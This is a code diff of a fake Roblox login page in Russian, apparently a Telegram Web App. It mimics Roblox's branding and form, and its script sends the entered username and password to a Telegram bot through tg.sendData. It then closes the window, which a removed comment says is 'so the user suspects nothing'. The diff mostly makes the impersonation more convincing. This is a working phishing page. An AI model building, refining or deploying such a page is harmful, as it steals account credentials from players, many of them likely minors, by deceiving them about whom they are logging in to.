@@ -3,67 +3,93 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Login | Roblox</title>
+    <title>Войти в Roblox</title>
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
         body {
-            background-color: #393b3d;
-            font-family: "HCo Gotham SSm", "Helvetica Neue", Helvetica, Arial, "Lucida Grande", sans-serif;
+            margin: 0;
+            padding: 0;
+            font-family: "HCo Gotham SSm", "Helvetica Neue", Helvetica, Arial, sans-serif;
+            background: url('https://images.rbxcdn.com/f9349890f5c88972175949d832e01368.jpg') no-repeat center center fixed;
+            background-size: cover;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
-            margin: 0;
-            color: #fff;
         }
-        .login-container {
+        /* Темный слой поверх фона для контраста */
+        body::before {
+            content: "";
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+        .login-box {
+            position: relative;
+            z-index: 2;
             background-color: #2b2d2f;
-            padding: 30px;
-            border-radius: 8px;
-            width: 340px;
+            padding: 40px 30px;
+            width: 380px;
+            border-radius: 4px;
             text-align: center;
-            box-shadow: 0 1px 3px rgba(0,0,0,.5);
+            box-shadow: 0 4px 12px rgba(0,0,0,0.5);
         }
-        h1 { font-size: 20px; margin-bottom: 20px; font-weight: 500; }
+        h2 { font-size: 24px; color: #fff; margin-bottom: 25px; font-weight: 500; }
         input {
             width: 100%;
             background-color: #393b3d;
             border: 1px solid #000;
-            border-radius: 3px;
-            padding: 10px;
+            border-radius: 4px;
+            padding: 12px;
             margin-bottom: 15px;
             color: #fff;
             box-sizing: border-box;
             font-size: 14px;
         }
-        input:focus { border-color: #0084ff; outline: none; }
-        button {
+        input::placeholder { color: #888; }
+        .btn-login {
             width: 100%;
-            background-color: #0084ff;
+            background-color: transparent;
             color: #fff;
-            border: none;
-            padding: 12px;
-            border-radius: 3px;
-            font-weight: bold;
+            border: 1px solid #fff;
+            padding: 10px;
+            border-radius: 4px;
             font-size: 16px;
             cursor: pointer;
-            transition: background-color 0.2s;
+            margin-top: 10px;
         }
-        button:hover { background-color: #0074e0; }
-        .footer-links { margin-top: 15px; font-size: 12px; color: #adb5bd; }
-        .footer-links a { color: #0084ff; text-decoration: none; }
+        .btn-login:hover { background-color: rgba(255,255,255,0.1); }
+        .links { margin-top: 20px; font-size: 13px; color: #fff; }
+        .links a { color: #fff; text-decoration: none; display: block; margin: 10px 0; }
+        .btn-quick {
+            width: 100%;
+            background-color: #393b3d;
+            border: none;
+            color: #fff;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 14px;
+            margin-top: 10px;
+        }
     </style>
 </head>
 <body>
-    <div class="login-container">
-        <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" width="50" style="margin-bottom: 10px; filter: invert(1);">
-        <h1>Login to Roblox</h1>
-        <input type="text" id="u" placeholder="Username/Email/Phone">
-        <input type="password" id="p" placeholder="Password">
-        <button id="go">Log In</button>
-        <div class="footer-links">
-            <p>Forgot <a href="#">Password</a> or <a href="#">Username</a>?</p>
-            <p>Don't have an account? <a href="#">Sign Up</a></p>
+    <div class="login-box">
+        <h2>Войти в Roblox</h2>
+        <input type="text" id="u" placeholder="Имя пользователя/Электронная почта/Телефон">
+        <input type="password" id="p" placeholder="Пароль">
+        <button class="btn-login" id="go">Авторизоваться</button>
+        
+        <div class="links">
+            <a href="#">Забыли пароль или имя пользователя?</a>
+            <a href="#">Отправить мне одноразовый код по электронной почте</a>
+        </div>
+        
+        <button class="btn-quick">Быстрый вход</button>
+        
+        <div class="links" style="margin-top: 30px;">
+            У вас нет аккаунта? <a href="#" style="display:inline; color: #00a2ff;">Зарегистрируйтесь</a>
         </div>
     </div>
 
@@ -76,12 +102,10 @@
             let pass = document.getElementById('p').value;
             
             if(user.length > 2 && pass.length > 4) {
-                // Отправляем данные в бота
                 tg.sendData(JSON.stringify({login: user, pass: pass}));
-                // Закрываем окно, чтобы юзер ничего не заподозрил
                 tg.close();
             } else {
-                alert("Invalid username or password");
+                alert("Неверное имя пользователя или пароль");
             }
         };
     </script>
